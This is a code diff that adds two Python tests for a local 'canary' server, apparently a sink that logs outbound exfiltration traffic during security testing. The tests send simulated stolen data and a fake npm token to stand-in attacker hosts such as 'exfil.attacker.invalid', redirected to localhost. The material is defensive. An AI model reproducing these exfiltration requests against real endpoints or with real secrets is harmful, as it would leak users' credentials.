@@ -66,3 +66,46 @@ def _logged_body_hex(log) -> str:
     import json
 
     return json.loads(log.read_text(encoding="utf-8").splitlines()[0])["body_hex"]
+
+
+def test_catch_all_mints_a_leaf_per_hostname_and_logs_hellos(tmp_path):
+    ca_cert, ca_key = make_ca()
+    ca_file = tmp_path / "ca.pem"
+    ca_file.write_bytes(ca_cert)
+    log = tmp_path / "requests.jsonl"
+    with CanaryServer(log_path=log, https_port=0, http_port=0, ca_cert_pem=ca_cert, ca_key_pem=ca_key) as canary:
+        ctx = ssl.create_default_context(cafile=str(ca_file))
+        for host in ("exfil.attacker.invalid", "webhook.example.com"):
+            assert _https_post(canary.https_port, host, b"stolen=" + host.encode(), ctx) == 200
+    events = [h for h in canary.hits if h.get("event") == "tls_hello"]
+    requests = [h for h in canary.hits if h.get("method")]
+    assert [e["host"] for e in events] == ["exfil.attacker.invalid", "webhook.example.com"]
+    assert [(r["host"], r["sni"], r["body"]) for r in requests] == [
+        ("exfil.attacker.invalid", "exfil.attacker.invalid", b"stolen=exfil.attacker.invalid"),
+        ("webhook.example.com", "webhook.example.com", b"stolen=webhook.example.com"),
+    ]
+    assert log.read_text(encoding="utf-8").count("\n") == 4
+
+
+def test_a_chunked_body_is_logged_whole_and_the_connection_stays_in_step(tmp_path):
+    """Node's http client chunks a body sent without Content-Length; the sink must read it (a stolen
+    token sent that way was logged as an empty POST before), and a keep-alive connection must not
+    read the rest of a body as the next request."""
+    import http.client
+
+    with CanaryServer(log_path=tmp_path / "requests.jsonl") as canary:
+        conn = http.client.HTTPConnection("127.0.0.1", canary.http_port, timeout=5)
+        conn.putrequest("POST", "/collect")
+        conn.putheader("Host", "exfil.example.invalid")
+        conn.putheader("Transfer-Encoding", "chunked")
+        conn.endheaders()
+        for piece in (b'{"token":"npm_', b'AbCdEf0123456789"}'):
+            conn.send(f"{len(piece):x}\r\n".encode() + piece + b"\r\n")
+        conn.send(b"0\r\n\r\n")
+        assert conn.getresponse().read() == b'{"status":"ok"}'
+        conn.request("GET", "/next", headers={"Host": "exfil.example.invalid"})
+        assert conn.getresponse().status == 200
+        conn.close()
+    first, second = canary.hits
+    assert first["body"] == b'{"token":"npm_AbCdEf0123456789"}' and first["body_bytes"] == 32
+    assert second["method"] == "GET" and second["path"] == "/next" and second["body_bytes"] == 0
